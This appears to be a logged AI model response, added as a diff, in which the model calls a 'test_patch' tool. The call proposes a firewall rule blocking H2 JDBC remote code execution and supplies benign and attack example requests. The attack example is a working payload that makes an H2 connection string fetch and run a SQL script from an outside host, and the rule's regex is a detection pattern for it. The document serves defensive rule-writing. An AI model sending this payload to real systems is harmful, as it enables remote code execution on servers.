@@ -1,0 +1,97 @@
+{
+ "request_sha256": "7ab79f5deac31802e3f5cc6e3ae3114ef201f80910b0724fd6b97945348e0a6a",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "target": "/api/datasource/validate",
+           "content_type": "application/json",
+           "body": "{\"type\":\"mysql\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:mysql://localhost:3306/test\\\"}\"}",
+           "method": "POST"
+          },
+          {
+           "method": "POST",
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:h2:mem:testdb\\\"}\"}",
+           "target": "/api/datasource/validate"
+          }
+         ],
+         "rules": [
+          {
+           "rationale": "Block H2 JDBC RCE via malicious connection strings containing INIT, RUNSCRIPT, or TRACE_LEVEL_SYSTEM_OUT directives.",
+           "path": "datasource",
+           "conditions": [
+            {
+             "operator": "rx",
+             "target": "ARGS:jdbc",
+             "value": "(?i)(?:INIT\\s*=|RUNSCRIPT|TRACE_LEVEL_SYSTEM_OUT)"
+            }
+           ],
+           "path_match": "route",
+           "methods": [
+            "POST",
+            "PUT"
+           ]
+          }
+         ],
+         "spec": {
+          "legitimate_traffic": "Legitimate datasource configurations connecting to MySQL, PostgreSQL, or standard H2 databases without initialization/RCE directives.",
+          "attacker_inputs": "POST request to datasource endpoints with JSON configuration containing malicious JDBC URL with INIT or RUNSCRIPT directives.",
+          "invariant": "H2 JDBC connections must not utilize initialization scripts or debug trace levels capable of code execution.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "capability": "Execute arbitrary code via H2 JDBC connection string initialization (INIT/RUNSCRIPT).",
+          "input_locations": [
+           "json_body"
+          ],
+          "vuln_class": "other"
+         },
+         "attack_examples": [
+          {
+           "content_type": "application/json",
+           "target": "/api/datasource/validate",
+           "body": "{\"type\":\"h2\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://172.28.64.1:7777/poc.sql'\\\"}\"}",
+           "method": "POST"
+          }
+         ]
+        },
+        "id": "call_7222197310371463330"
+       },
+       "thoughtSignature": "EuQ2CuE2AVjVB3vBUN8nIura1fxFzCBSRbPGYVnkKkIAfPRAPbk5sbw0yyVLvsGqztkdzrdTdNc7Hp02Co2KFlqw2C9+3ksrK2X5bmOVPdMMrLU8KnMuOm/2R3x3l8QYig+kaOn0P/SAyeEhSIDpTDIYcJJ9QBw6y7DsdtDh+9aQT/Nmlsu+YkdBgXMWqAT0hEG4MQ/1wgFfcRgXsNVVw9txgsAc/hJwYSXK3g0avWCeyXWE1iM9qLJse3SYaLVfq8nyIBpbAEJZSqBLq78xJAvesKSKh3W6g/jy7F6GjtFChYV+uhISc9+vnC+7sLl3psQmPQulH+eMb0BD/l6rw3jF38FA0KG6wP5qR0bhlwl8l8tzSlP7wqisbalCxijdoWODGbdAxB79zilENuaNZxGKctrdUheQ+KVNwr5G5GuBeEHJC6iarXAWA5rRdRKGBNq3j3DjFlKohjI2oOvLicjKTacG2P1TufCLwO+uoDDwRTSIrt7QYQJqwN2GS2PGmvxiPvuQLNfDlv7zJU+0j4nGQQisYe+CyvXZfnUBc2J743Z51rH3+Amqczdvz5FrRIm4NcG2EmSUvKuK6svidvOeonQYCiTsduSMLaLFxUVxNliOp/LfYUVmrw3uoHIvVxs89vclrwBCxtAWiicOz6NgZagMYjxcJ7xhfqiuBfeuJwZWQYzT90tiyngIZSrtPR6wxrXL+YL2BfpGBCHHSk3SXDAnrXZush6nn5zAuCG3yez3pcuhnG/S1ugqX5unDCy9MfQpQ3otwRqoyuHCOT2FGf7thdK4sTFS1ypue3abAji0K1ULhkMtt8E76fxbqnvu0r4pG+0py29VTtWmHr1ZuWPmWK1a0DNWYeRklPxKM6v0CiVzvlH+cgdPwKKSTz6Rxdarx412mNBp5YotZHCWGHrh6qN+pQE+yWnqtfZtWQllQSLpZSjQ0+eU16GiuLHprsnBZaVM6PEJmDRwTxoydEIEsUeqIKGrwjYZZXF2afrkf4IDRwObB38JE6XAbCJ6bdIXNp8XAKaymqy1mIWCR899Kku7lDyx5oC5EcNjFsqK2JzeVgvZIgfd9gsTkF3E0X11r/O3OJJXBMM3m99+Z810xSYU6nBSoX5GfoH9XwIow5MPrMyM+kWGQJyuWerBGttgAAw07WuvCz5xvHgc+uVEyLAwcSadd4hmeVs0UTCNddl1sOhT4vnnfoYm2lFI824/xkVy8G1fbXsHxJeiDnQkCa16Uuqr0i48s4hySFOm58pN0tK5t78e6BsSex2OpKBU0tkTVM2O7NuhWa7nvsl2a0fl6YGNRpkj8LkvVWWY4z39ZwgghVlf6wFNH3BY4ixyVzphds87QdqXmu5QmudNGLXMo+EXLCqOlkSbeMizX+xK3HhDoOWHSghaK7t8mFB826bGtRYINTTSM1A7aZzmfUKLR4XmLNUMOtf9IwJT34Aw3oQUEvQFjS7k0e2hre+fgIHUM5cOmrkBECtUyzKY7oBZaB4GP4aYlmmTrY070mcufWC82XMC74u8OinX8rjGcgQpJTQNlj9XSogX7WiNZxu07nWH+jNHSv0Znao9WEGoi6Qch/sUFQ/U8RAgh6QTodESgyNWiu+tnAA9TBzD9NllBsSLx8tOJkm5XCPJAMHAEv0JExAfAM0QtOhm8feHihZnOmvq5hSO4SsJmjDHLMyYG2oc1T6oUCPEbLZP4xrUcwwZkIz8lcNnckIr2Vmy/87VpOHcGqeaf7C5JY4QD9FGhP1W2tmS46oCOWbKH/NWNXI8WT4Evqbz8sa6Lu7HyeeWybfc0r6dCqGndSu19lnDcRdA0YvLK9e7B4IS3TmL26krdOfU+sx7yXjkFORdcUlYLhivFWIAbaY1t50abL42526zdJ0YnxgVyvQAGWwL/zoqFxIMIuK/KYtRx93uAB13YZhTkueW0ecAeALp5ggzIS69aPQOx5zf49L4ztYLtutnXyteL+aDIwUIqIkkUaKdzPNL0dHr9Kq9LnqgGJuxWdRTXSCWhl10o5hXvCMKS2xtDH3jpH3wDp0wpvcCRQaXbjP0ioKBoecNYNQ5MFllhKpC7W6CJ0Rsj1LiU1rsvKiyhh9qpbpErPgUOpzJZSVmfrTRfmO435HgzmUyvHRADrcsbDPKzkEatG/H6hibte5MNFvbmWdX3PgYOWoS/BJ1uhN7DsD+fbvlWCQHtXX1DvjYz2S0h0B6C7GTa0aq9FHIueHzeaZCDqZ1TBcQ6uSNya9A+xFzt682LrsaANYRlS408DP52jn39DMw5f+VZCHqtt8JCCDvLpiGL7ciFhMuaucQ0KIq3BwTlV/gWIj00l2VGUz/Yi0JQ1nRfGgMLrmqS2ht0fxtTsZkakdfGOtgtN+chG6Yhe1oz4dJ1W8ZCMM4/Vj2ayY9gQA3fYVaQ1Qm8bZIGPpUj+ihGWqUhsZhIZFQ35PYgdON0jTexp6dc8TfQbDGWb+Fs/wbqjpbP3WoIA2+iEg/4qWOnBU542SWeTzAnhJChQ+2xnZXGSn3R1i17nZHXnvJ/Tzs1iRHZzwFehPMXuQvQOnlkAA5S2FWPkVBoHXHhrnCWBBmavTa9yK+QZqlBatKVJcmKUW8jGuLWxDabbhamfqKCcL6UfR5RbPobfpIkV2kPlUY6IxrvgiuMfl8YYJtNcqdMn3n9nln/2zpiTCEZ0QRaJYUPqt30xqfHlVifC+TNfuXMaWycXtaDiYlZI5xUNcijcWJKNdSq/J4rNT7GnipZ2hLHx8nwLYcPBJADxSirKdf8bL3Nr0UEjEWPpi+R6uP7WBKJpOgJx1u53uwUl8d6pCJogV1ZLa3QBo8+/YHBvuk9igFFOk6q3AYKaREnFr39ts3KU9RH0JtXROH7pAAsPOpFZBhmHRVpwWwpfn/ovMUFcrHbLhrdOD85LZIBlZjjTHx9mHcw2/2RoMrvCTMw1+Dvbl7RYjtBhUR+dyDZwUc8DBfWA8uKlP/HJeQmwwlurBJrdNKZEUIWwfs3/bKF3UXexjncHmquRKCX3XcWuR2qQLq3hkl5ZUJTFV8eMBYQTfHRXjO/c0LebVzQuIv0uF7iuy1nSUGK1cnpwtvgAtH/hAvulR3xvHj4jJTuWSjz6hzyWYgy7VEVMPzbbtDtXaRULnio7tQV6OccXGaRu9RcfYCwbPJTiaV+sDG74sxkASHgxGk9Lj9hf8aSsbX+T7+t7iKkEhBnNyt7fmjbvTMqi0hl10JR3ECv5+9KGTcYC3bU9r/hfZ4KwbEr6Jtwqg30TmWlFm39nlpkz1nYRJFQZrHu070jumYhgmy1FZQZXONeH15KY6ZOxfYz3UrIuF3c0a1oGqs0oF/7BLVqaQo2IDkewAyXlyEcjOdeqKuLLAeb7l0UUOb8eXUx4WpK2NY9/pTd6KOTrIvjqEd8xVgEGYW5dc9lhWVxwaKiIPWqW3G3MXdJChUsLQPAYBoT1v5edynvwjPgd5RCDlCM5olEqo2dNcFV7vt5r3HdGB3l6VME8yHRzU6bPDpKwRyaMqJtGFkiZcmxc8tyomTtkjcWfIN/nan6BzjeJsGDe3GnzjNAoPVndShyMJ7GZjyHorLT/mmYf03Mxn51VdOvJOWAFzfEALsi/jpOvWaBC7vtkvCH0DmrKLREkR/dl2QJjTAsYnw/fxw/s9OHP4ZdzCThicrOziwSqbAWrgPCcwN4iXSj1A4PobIpeDfoFwf/rqsFzIvmhq13RpAD8nqeRyBzYIcfcWllg4T0afyI3c8dfpL5c2ZxEFe+BPDkdi9hgoheMtAu+NwZGik0zkblv7j/KpS1I/cV4Vv9dxir34pWfjSVHYchmV7xw88C5SD3Ncm8rKbLwbeBhlVdxcjTomNs6lvN5mYpULx307qFprk5uObobia99HiCITBw6bG8gIyOipAP25DWkOS+yXkRGsKeJ+09vI/ri3LCsfhOWAdQJBLGQbBfV7j2zR6T8BJ+hm8/y1R+wmULRnX86pySKRnfT/6OggJwOAHU9FQPMMv5B0UcWgbg0cGQAxChaj6mqiktnds4S5RzfFVO9jpMiH3RzYc/caMukm6urkkrCgX/vFts2zaO1O8TJ5+C2/ST1xA3364HPveQ318s3S2nh+mx64ZuBoBXYOwJ/FMV4ldKLrEWRAk/LkMV6tExlRnl9rE1iUd0m/DlnN2XgQrXnhQMOkgYhJZQoRFoRksBQDcpScM2e4YAJrc2gmYk/nt/BNbfyMEco1TyupyR+fUYQbHSL9k3uy0GuVRuKSxcTNOQKWOdlUTQs+Jq6q1msWdXs2jd8YB7oAwsyGKFYDYfm5PeUHiED9NhVwz0g3hxGXle/+Vu8DLoEmvegMAh1NRDpn33yJb/GZTKkaT+dSqdhctqZX2dk1+AoR6a/I8pv2v6ZlWy8KwK/ttVU3vsiMvuN3iApUysUIfcPyNOSWuelUwUOe6ZXTNleiw3Oc8EGY4zW28mJgLzOXslrXgzhKprmlWlNvzbUCUa/fFARPjYY7jNQZ1P+sEvUIWVgcF81vevoZBaaoF21P0aZH/lixWFGDYqEsvUzvp98MCN2hiFR2XVTu4LPzlQNJTNpFAxDKIKdJgSD0Qyy2zNfsDYVe5+TQI0MRziHs83Dk39NdyQFILgKkKYG/eYjWrpU6wNxJxNvNdYjRW3vuSvfNoBUBxKkQP/nxGM8mKG5m++7W6JtI/fT6awNsGmW9UeN1UajgtAjhqtYjWDx1p/1aB2Rup4jX6szJh1lK+1KUGcMZ8a5SRNb24nWctmOxXPynmgpmiBQw8C8WWtwy+bFBra2QNuhXsNOTdkUYo9lp1NetRhWMnbhJtgKO0JFZEW6dJNC1Y/8K6VyKzqVxd2R1yNX/fp8Prbxng/4L8AwT2j2cr57McrH0jHgyoh1TxwJk2uk23Pi1xMRVtVwkGUIg35mMpp7Kfo8LW9UEGA/sGlC6DrMdEa+1skYRElGGOOY4hMsmLLFeimAIjDRSFSDdBrSqvxljRKd3RKs3x2dQo11EtXVamXjm0JsQFjZ+riDHE8DCyxm9gY5Yv5Wsq6rxmgJNasIRev3FEFUWKqMqS+J6nGdCQqm+WUlS/Q6dunqCpyy6ASqusNVUgqTPbwthpx7kBSn7UiDJ9AFWdd2Aln4YdajTLPsPZMWI5BO3NUFEohop3efml3+f+bBq88JyN3zGqtWN4tgiHoGKV+uVX/XD2NPOqvo7zIt64H1k/YyGMecaUMeaih8f32H2sApU00KB0HXzJdepEADOTyMmUlJHjSZIxWhr9M5DIPauARGkhDYF2k/Xkq8VTmZbmYROxponwTWUSVUFKMs4zCbSiGI2jNL8m6Ptqv/bt8YFOyPevBiKgc00NbY7gUSrd7wcEqwzvv82GUbSCn1fGP8WrrWYeC3y6Cdug2cbPH2uPvclqL6814GMdpID9DazVxpgTcF4jDarTgtyrjaYdnXLe9nvn2segVjBYu+F3WOM6MmSceXmquzh+LOkIdKRZKzAvaGd9fXDWaXi7cQrGAOZhcBZwZhumgqqqBfLXeu9boqMzUvCRiuo9nMvclILyHzjXmmGS0lSK6ExkexvI8MzUUC2mP6rE8Hi2qiNoHsCn5kQMHDn9T4asibcFmG9u8n7bWXqRfvQtyjmrAnMGPvOVKcMhOqsGfyxuvjmT1SqVI5p2nMiVJAEjnSZ/aZaor0sGpJVCUSURyKPZ4X2qsuEXC4EgMDJR3NfOW2qLPVxgYUr8u9xKc06NVvyiYw98Z/HiTzuPFmFTEGg9FCMwVnGTecXIxPU4dOI7lP4fPIEapAu+yYIvOMtwqOpHeXXX5roThaxlnGWX68Ahn8CtF3nEZYoWov0NeK/pw2FnUgiYYom0UdNYYcGHfgpI9W4qtQWVKuYhFAuev106QZ7L+7JnkvqfnI7PKfUUdBawzO0VCRM7MLLk+W/fAKu6ZHyOhFIzMzuuvsTktUEB/yUW62eIYKB7jYAd0Wh7s9HvjOrym3pVrO4RHH8vVOwTCtB7btCQRBMcUq6iHiKfI3G4juC2iaNhc/9OPYudMF8hMCtip22ewizRWsF7htCYH+Ao9tyybK2lnNVtb8+V8/wOeT8uooMsDoQsiR7OXFYgfCTNhmwjutTgj7fpaxiHSXtxR2IfoNhfNqDpOM+TIaD8qTxQbtdCwgQdxJr+95kuRO236l8f1Z9gPz+E6gRghpLKPbeJ3c6AbbEoDTV+ITs52A2V3PvyvTY3ugNApTjA+ANr3582kK2V0UJB5CXa9yGcDTqNpsHtPsqaDcz5zgL9fNQS0koaaXuyedLz29jpU1/DDMPONBjQ+Rm4hvqoUL8UaCz01yYqUhOrsn9gVSWgVrP2uR99VHGdEn4OYYgCurghc/ZQeOwyAcbVBXQfJylfnYvEOpwlzxm7NJ0RTmPhLkClkVvrDFZnn2GCLGDZd2y4lw/SyNui63Qa6Lpyn/fzKLaBjhosl5F16nzKGUi56ZnhPdFRp++MlY9sH7ElhjhjhIimHqxVAi7+BBe5YEsxPNdur+NPoIWPnmqQU/pLLmpx2mTRXpI6n0xr7Aj8MBVifZptwZjOVN1pJrldaudIXA7opA+m6ENw78XLxvzuoUCw0n45f0CP32y2cFuAHjghy/ML55EzuGyCGtVq6FQ5rBF701OP8RXJ7RU6iMlQ0DkOwHC2IP1wRP/JffwUneRGvLMgnShSEmQF0h30soREQ6Z32HwiSymno8HpI+eZk2qp5PIljxHOlopHHfogUyobQCJC6qvkWRdytEIjb0Hz6v0uEF9nRG0OvKCI4E36QRCTtUsVxT3NqEOWM6VF3DrJE+uXkpirsjrxg9M0WnzxcnuiJSCUzFaycWijRccZMoi6EqsVq9METzpuS1MkdiPDNlgJkUvtElwDqyRexwBTSwFeabNK/z1dgq7881lOdzoVIlXOLHC0rghcGZ9OChVXZZ4hDunxfgNPcjim6G4lJVfTJmb8icHp9fSUe6R3PXCS21fZtDS0OhoWcDA0eyFcxloQaWTKjZruFUahcYsNsIwqzXQp68x8oycEkqhIuA6CGpSMcxgIIL6Y4IYG3k075GRWC46Gii60uzkjNaYzhVLXiKtGiHujvw4TfmYnZnDa/TWS7ReE9N1rfruMAYb88sdqeTqzqUHCkRvwG2aXuS/MKrx7STNH0OyOBc41t2wzzMHhm0geTo77tgd3enQCkHAjdJTkAko5WD4+yjE+E81XRSXy19OKu9scCMnapAYvJ2B3G3I/4i9Dj3VQDH5hmWhEbYWyF24vCEFLQdYd828icIuyDfZZ1PLTe5pfvbgV2Hc7FBnhtTdzwHZzwnA3Jq1G8qSGhYdzz23Vw3Y/nrUN5pvbuZnEdbJwFZsXVsGC8+PE6itnBmikIsNbrQPJs1UN/6nlhRiqCIECnw3O9O1wlJmtKkbDXkbjLDr4NkjxCube0zdM6Q8yq50elZOeO2/PpPtfLHAOgE24Pe7MkVUr1TY07CCXpBtUqJU1kaoK5o4HkKAN4nbMm1uinr2Fktx1Xp19FbkpbdxbhOJ/ju7KFj3eVmpyebMCpc7Yk9Y0KitPyacco1CVvKR/vW7TCvFoDSHqdEg2821yTCqz7Ux4JGXPFihE1azJdFXB7uW4OwE2D8s0wl0dBE9j8ZaWLz2JPcZjS1/YCnQrqJREQaLH7JI6BL6FLUsG//gRSBGQposnXdxR8WoPKWsflWziUZ1W+geZBYv+gLPVEM7aMkKZi5WH0jyFVCYBoQ8KV3EnF3P+BKjMS788gYWEJjz/noizbiYSxOT/HPnuFxsJM71QVi3yu4foSCqPy+iW11nRvAsNOEFOi6SbH4lc2xPRudmAaCEmniEWypj36mymu0b/slBQWR9t0gl2PKFm9vdOYfWlj0wwa6d9jV3r8eDghc5xRnVDgV4JjazPFFR3GNki/GlmPrlNQxmvyCciar/fDWrJLgi/C8QInLGkMn3upjuMoF7d52VB+RlbfkkyzPv1LzmH782uCNWfxUYpKcbTX2nXHsh9mz6LMKUvCuekuY9Md0j52vraZyRaKPIKzr8rWGkUQ43EXyu6qXkqZkQswexpfjfrTr/Z5gr76pMB2wXlhgyo4Zht7Wp/Cu+xgxDWfaWz1SCSKSVFBRTMEvsJIhk2j+nI0anwgHo+IG+tfMlOTAM9/atq9K/iIFb3zHMktF8wIcLgGbWffsVeJaIALckBlC5KHlwEf7DD96eeiT6G9Z5KtnvWOB5rRN46X67XUiTmgZ4ROgNlilpg9wK0R8kxYYxcHJ7l2/EY1djM2nFCXNS0g1DQJMN0p9F0OoFtMGBCmAWB5Fa4AVElZMpP8wSonnrlnDtS5JXkCcQ4QoKnnKW5yRUYYYiwDiW2GPVwXyinKyKlX+t0SXI8SEeAS+nPoNQukkmMXcrU67RW4vqV4d7izQVlH810jv5At41t2lLYJgho5kiRUS4HVTqDzkUZ8Ew7vxu0RLchypGUMgsjJxkfA+bKfzUMbo4JHLF2vKTkcZbFows6fFFKQgFNEQpny94q11sg/CkjferrcJUMuAVQVwqqU+T1kEygiIl2elnJRrCRYVGUFPv5jhTYq0T536wegNb5Jon3dfsAhRQlhw0dT5RDlJzTRUtBKK/k6crDOSrMLKfCNSq8NfSk2MUbFZx6KYsNYs+CksHwvbTPjpfV2J4SssE/nhfKvMdsr683mSNcPtzgX1n3yGjEXdnsCeC+nluuGqA6xcRVBdlhaiogizWAdIfOCOkw1DUiWrZMoJ8jgq5DCIPnihFx2f15A8j8AXZHjFQyQyTpBJwvikd9tV0Hnwg+CcMwduiaKKzlzL6D0m3XYWj3KBPpRt7r+Qd72MfpEzZL9T0BOts8ECToXfxEXuqOP5eMib0DstqpliLx2d6GTRdaEuSOZQ5kOLim8n0QIbcw5n1tBgX5lrbi3iNWdGMcyNbAyuj3C+cOJvBzHAzNt9FNdZOQbpdXV0vGVKlPh+zSDcvSU3wGgAiLI/kjdpZKLJFOb+fqBrtzJwujhiiaY/0jCGJ0AIcHrts/0I3CeF6m1hwi2VZHQxAe0OpvO4cFdBWGfD0mvxGC4+Re2XTvwglxoQA7wt0Y1nhQeTnwmYRNn2W25gbtjDmxsGkwGPtI8pBfaVzM39lNeXt5JQbp9llyYdD7wB09s9KkODr9IVRQ9OF//hwcQztixpe1SG9xlfoud4OFivNo68/alFTSK0T52bf5aaMTwRugWHiORQE/ujKJgeSrL2X/T+ZFzT1/IOo8pxaYlvABzBx2xZNCFPmpeXkTpDWDmDq5sWmoI6nWf+blRFQjzoahQQsExl1sJNiItZxB+dp7pHAENQ=="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 8584,
+   "candidatesTokenCount": 471,
+   "totalTokenCount": 10844,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 8584
+    }
+   ],
+   "thoughtsTokenCount": 1789,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "yksUa-rIFNyunsEP3ZSsgQQ"
+ }
+}
